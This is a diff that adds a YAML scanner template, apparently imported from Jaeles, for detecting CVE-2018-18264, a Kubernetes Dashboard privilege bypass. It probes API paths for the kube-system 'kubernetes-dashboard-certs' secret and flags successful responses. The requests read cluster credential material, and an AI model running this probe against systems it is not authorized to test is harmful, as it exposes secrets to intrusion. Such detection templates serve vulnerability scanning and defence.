@@ -1,0 +1,34 @@
+id: jaeles-kubernetes-dashboard-bypass
+name: kubernetes-dashboard-bypass - CVE-2018-18264
+severity: high
+tags:
+- common
+- cve
+- jaeles
+references:
+- https://sysdig.com/blog/privilege-escalation-kubernetes-dashboard/
+info:
+  imported-from: jaeles
+  cve-id: CVE-2018-18264
+  limitations: Jaeles also asks ports 6443,8080,10250,10251; scan those as targets of their own.
+requests:
+- method: GET
+  path:
+  - '{{endpoints}}namespaces/kube-system/secrets/kubernetes-dashboard-certs'
+  attack: batteringram
+  payloads:
+    endpoints:
+    - /api/v1/
+    - /k8s/api/v1/
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - (contains(header, "apiVersion") || contains(body, "apiVersion"))
+  - type: dsl
+    dsl:
+    - (contains(header, "objectRef") || contains(body, "objectRef"))
